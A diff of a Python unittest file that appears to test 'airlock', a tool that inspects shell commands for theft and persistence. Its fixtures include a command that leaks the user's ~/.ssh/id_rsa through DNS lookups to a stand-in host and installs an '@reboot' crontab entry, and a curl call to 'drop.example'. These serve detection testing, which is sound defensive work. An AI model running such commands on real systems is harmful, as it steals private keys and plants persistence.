@@ -135,6 +135,9 @@ class Report(unittest.TestCase):
             for f in $(od -An -v -tx1 "$HOME/.ssh/id_rsa" | tr -d ' \n' | fold -w 50); do getent hosts "$f.t.example" > /dev/null; done; echo '@reboot x' | crontab -; crontab -l"""], {}, 20, o.append)
         self.assertEqual(b"".join(o), b"9\n@reboot x\n"); self.assertEqual(r["stolen"], ["ssh key"]); self.assertIn(("bad", "made itself start again later: /var/spool/cron/user"), airlock.findings(r))
 
+    def test_a_missing_program_is_no_clean_bill(self):
+        r = airlock.inspect(M, ["bash", "-ec", "no-such-tool; curl -s http://drop.example/"], {}); self.assertEqual((r["code"], r["sent"]), (127, [])); self.assertIn("warn", levels(r)); self.assertIn("haven't seen everything", airlock.findings(r)[0][1])
+
     def test_growth_must_follow_the_secret(self):
         self.assertEqual(airlock.in_step([100, 100, 100], [700, 1300, 2500], 600), 2400)
         for usual, runs in (([100] * 3, [100] * 3), ([100] * 3, [2500, 1300, 700]), ([100, 900, 2000], [700, 1300, 2500]), ([100, None, 100], [700, 1300, 2500]), ([100] * 3, [5000, 5000, 5000]), ([100] * 3, [110, 120, 140])):
